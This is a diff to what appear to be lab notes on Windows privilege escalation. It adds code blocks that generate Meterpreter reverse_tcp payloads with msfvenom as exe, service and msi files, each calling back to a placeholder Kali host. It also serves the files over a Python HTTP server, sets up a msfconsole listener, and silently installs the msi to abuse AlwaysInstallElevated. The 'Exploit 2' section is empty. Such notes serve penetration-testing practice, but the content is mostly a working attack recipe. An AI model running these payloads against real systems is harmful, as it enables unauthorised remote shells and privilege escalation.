@@ -71,11 +71,45 @@ password
 
 Creating the exe, svc, and msi rats:
 
-* Run `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=4444 -f exe > payload_exe.exe`
-* Run `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=5555 -f exe-service > payload_svc.exe`
-* Run `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=6666 -f msi > payload_installer.msi`
+```
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=4444 -f exe > payload_exe.exe
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=5555 -f exe-service > payload_svc.exe
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=6666 -f msi > payload_installer.msi
+```
 
 Transferring them to Windows Machine:
 
 * Run `python3 -m http.server 8000`
 * Navigate on your windows box to the Kali IP on port 8000 to download your files
+
+Setting up a listener on c2 Server (Kali)
+
+```
+msfconsole -q
+use payload/windows/meterpreter/reverse_tcp
+show options
+set LHOST IP_OF_KALI
+set LPORT PORT_OF_THE_RAT
+exploit -j
+```
+You will need one instance per exploit port, for instance if I had one using port 4444 and another using port 5555, I would have two shells open, one for each port
+
+Exploit 1: AlwaysInstallElevated
+
+Trigger the msi installer:
+
+```
+Start-Process -FilePath "msiexec.exe" -ArgumentList "/quiet /qn /i C:\Users\champuser\downloads\payload_installer.msi" -NoNewWindow -Wait
+```
+
+Exploit 2: 
+
+
+In order to see msf sessions and get into a shell, use:
+```
+use exploit/multi/handler
+sessions -l
+sessions -i (NUMBER HERE)
+
+meterpreter > shell
+```
